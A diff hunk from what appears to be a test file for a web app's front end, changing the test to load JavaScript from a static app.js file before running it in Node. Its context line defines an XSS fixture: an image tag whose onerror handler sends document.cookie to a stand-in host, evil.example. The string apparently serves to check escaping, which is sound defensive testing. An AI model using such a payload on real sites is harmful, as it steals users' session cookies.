@@ -54,7 +54,7 @@ XSS = '<img src=x onerror="fetch(\'https://evil.example/\'+document.cookie)">'
 
 
 def _render(answers: Mapping[str, Any]) -> Dict[str, Any]:
-    script = ui.HTML_PAGE.split("<script>", 1)[1].split("</script>", 1)[0]
+    script = (ui.STATIC / "app.js").read_text()
     source = f"const ANSWERS = {json.dumps(answers)};\n{DOM_STUB}\n{script}\n{DRIVER}"
     run = subprocess.run([str(NODE), "-e", source], capture_output=True, text=True, timeout=30)
     if run.returncode != 0:
